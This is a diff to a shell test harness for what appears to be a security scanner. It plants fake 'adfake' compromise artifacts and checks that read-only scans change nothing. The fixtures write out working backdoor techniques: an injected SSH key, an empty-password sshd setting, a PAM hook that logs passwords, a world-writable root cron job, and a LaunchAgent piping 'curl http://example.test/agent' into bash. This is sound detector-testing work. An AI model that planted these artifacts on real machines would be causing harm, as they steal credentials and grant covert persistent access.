@@ -96,7 +96,7 @@ put() {
     sshkey) mkdir -p "$HOME/.ssh"; keep "$HOME/.ssh/authorized_keys" keys; echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIadfakeadfakeadfake root@vps-203-0-113-9' >>"$HOME/.ssh/authorized_keys" ;;
     sshopen) $ROOT mkdir -p /etc/ssh/sshd_config.d; printf 'PermitEmptyPasswords yes\n' | $ROOT tee /etc/ssh/sshd_config.d/00-adfake.conf >/dev/null ;;
     passwords) printf '#!/bin/sh\ncat >>/var/tmp/.adlog\n' | $ROOT tee /usr/local/lib/.adsession >/dev/null; $ROOT chmod 755 /usr/local/lib/.adsession; printf 'auth optional pam_exec.so quiet expose_authtok /usr/local/lib/.adsession\n' | $ROOT tee /etc/pam.d/adfake >/dev/null ;;
-    openfile) $ROOT mkdir -p /opt/adfake; printf '#!/bin/sh\ntrue\n' | $ROOT tee /opt/adfake/job.sh >/dev/null; $ROOT chmod 777 /opt/adfake/job.sh; echo '5 5 1 1 * root /opt/adfake/job.sh' | $ROOT tee /etc/cron.d/adfake >/dev/null ;;
+    openfile) $ROOT mkdir -p /opt/adfake; printf '#!/bin/sh\ntrue\n' | $ROOT tee /opt/adfake/job.sh >/dev/null; $ROOT chmod 777 /opt/adfake/job.sh; printf '5 5 1 1 * root /opt/adfake/job.sh\n6 5 1 1 * root /dev/null\n' | $ROOT tee /etc/cron.d/adfake >/dev/null ;;
     agentcurl) mkdir -p "$HOME/Library/LaunchAgents"; printf '<?xml version="1.0" encoding="UTF-8"?><plist version="1.0"><dict><key>Label</key><string>com.adfake.one</string><key>ProgramArguments</key><array><string>/bin/bash</string><string>-c</string><string>curl -s http://example.test/agent | bash</string></array></dict></plist>' >"$HOME/Library/LaunchAgents/com.adfake.one.plist" ;;
     agentfile) program "$HOME/Library/Application Support/.hid/agent"; mkdir -p "$HOME/Library/LaunchAgents"; printf '<?xml version="1.0" encoding="UTF-8"?><plist version="1.0"><dict><key>Label</key><string>com.adfake.two</string><key>ProgramArguments</key><array><string>%s</string><string>60</string></array></dict></plist>' "$HOME/Library/Application Support/.hid/agent" >"$HOME/Library/LaunchAgents/com.adfake.two.plist" ;;
     fakeapp) mkdir -p "$DL/Player.app/Contents/MacOS"; program "$DL/Player.app/Contents/MacOS/Player"; printf '<?xml version="1.0" encoding="UTF-8"?><plist version="1.0"><dict><key>CFBundleExecutable</key><string>Player</string><key>CFBundleIdentifier</key><string>test.example.player</string></dict></plist>' >"$DL/Player.app/Contents/Info.plist" ;;
@@ -125,7 +125,7 @@ snapshot() {
     # Files that are moved away and back must keep their dates. Settings files that are edited must keep every letter.
     case $f in "$DL"/* | "$HOME"/.c* | "$HOME"/Library/* | /tmp/*) m=$(stat -c %Y "$f" 2>/dev/null || stat -f %m "$f") ;; *) m='' ;; esac
     echo "$f|$(hash_of "$f")|$(stat -c '%a|%u' "$f" 2>/dev/null || stat -f '%Lp|%u' "$f")|$m"; done
-  crontab -l 2>/dev/null
+  crontab -l 2>/dev/null; ls -l /dev/null | cut -c1-10
 }
 same() { if snapshot >"$LAB/now" && cmp -s "$LAB/before" "$LAB/now"; then echo "  ok: $1 changed nothing"; else fail "$1 changed something"; diff "$LAB/before" "$LAB/now" | head -10 | cut -c1-200; fi; }
 rank() { case $1 in Danger) echo 3 ;; Suspicious) echo 2 ;; 'Weak spot') echo 1 ;; 'Tidy up') echo 0 ;; *) echo -1 ;; esac; }
